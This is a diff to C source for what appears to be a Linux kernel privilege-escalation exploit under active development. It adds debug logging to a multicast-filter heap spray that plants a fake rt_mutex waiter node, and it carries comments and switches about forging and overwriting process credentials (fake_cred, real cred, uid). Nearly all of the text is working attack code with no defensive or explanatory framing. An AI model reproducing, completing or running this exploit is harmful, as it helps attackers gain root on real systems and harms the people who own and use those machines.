@@ -150,6 +150,7 @@ static volatile int g_t2_go, g_t2_owns_m1, g_t2_done, g_t2_ret;
 static volatile int g_w_owns_bf, g_w_owns_m2, g_w_queued, g_w_returned, g_w_ret;
 static volatile uint64_t g_fx2_bits, g_fx2_cred;
 static volatile int g_fx2_go, g_fx2_ok, g_fx2_uid = -12345;
+static volatile int g_xmc_ret = -999, g_xmc_mreq = -999, g_xmc_errno;
 static volatile int g_fx_phase = 1;   /* ★A366: 1=装 cred，2=NULL 写 fake_cred+4 */
 static volatile int g_fx2_go2, g_fx2_ok2;
 static volatile int g_pause_go;   /* ★A375: gdb 暂停点（guest 验证用） */
@@ -1584,7 +1585,6 @@ static void xmc_spray(uint64_t X, uint64_t lk)   /* ★A432: 用 MCAST 264B 先�
     memset(&mr, 0, sizeof mr);
     mr.imr_multiaddr.s_addr = htonl(0xef000001UL);
     mr.imr_interface.s_addr = htonl(0x7f000001UL);
-    (void)setsockopt(s, IPPROTO_IP, IP_ADD_MEMBERSHIP, &mr, sizeof mr);
     memset(b, 0, sizeof b);
     *(uint16_t *)(b + 0x08) = AF_INET;                 /* gsr_group family */
     *(uint16_t *)(b + 0x88) = AF_INET;                 /* gsr_source family（随后被 pselect 覆盖） */
@@ -1595,7 +1595,9 @@ static void xmc_spray(uint64_t X, uint64_t lk)   /* ★A432: 用 MCAST 264B 先�
     *(uint64_t *)(b + 0x30 + 0x38) = lk;               /* X.lock = mirror */
     *(uint32_t *)(b + 0x30 + 0x40) = 200;              /* X.prio > waiter 110 */
     *(uint64_t *)(b + 0x30 + 0x48) = 0;                /* X.deadline */
-    (void)setsockopt(s, IPPROTO_IP, 46 /*MCAST_MSFILTER*/, b, sizeof b);
+    g_xmc_mreq = (int)setsockopt(s, IPPROTO_IP, IP_ADD_MEMBERSHIP, &mr, sizeof mr);
+    g_xmc_ret  = (int)setsockopt(s, IPPROTO_IP, 46 /*MCAST_MSFILTER*/, b, sizeof b);
+    g_xmc_errno = errno;
     close(s);
     (void)X;
 }
@@ -1800,8 +1802,10 @@ static void stamp_waiter(void)
          *   且 [9] owner==0 ⇒ 干净退出 */
         uint64_t lk = getenv("G12_FX1_LK_OFF") ? bits + (uint64_t)strtoull(getenv("G12_FX1_LK_OFF"), NULL, 0)
                                                : bits + 0xc0;
-        if (getenv("G12_FX1_XMC"))   /* ★A432: 组合载体 —— MCAST 先写假节点 X（waiter-0x50），pselect 随后覆盖 family */
+        if (getenv("G12_FX1_XMC")) {   /* ★A432/A434: 组合载体 —— MCAST 先写假节点 X（waiter-0x50），pselect 随后覆盖 family */
             xmc_spray((uint64_t)g_stack_base + 0x3ce0ULL - 0x50ULL, lk);
+            { char _b[80]; snprintf(_b, sizeof _b, "xmc mreq=%d ret=%d errno=%d", g_xmc_mreq, g_xmc_ret, g_xmc_errno); mark(_b); }
+        }
         uint64_t target = 0;
         int k;
         if (getenv("G12_FX1_CREDREL"))   /* ★A407: 直接打 real cred（活指针派生，无需符号） */
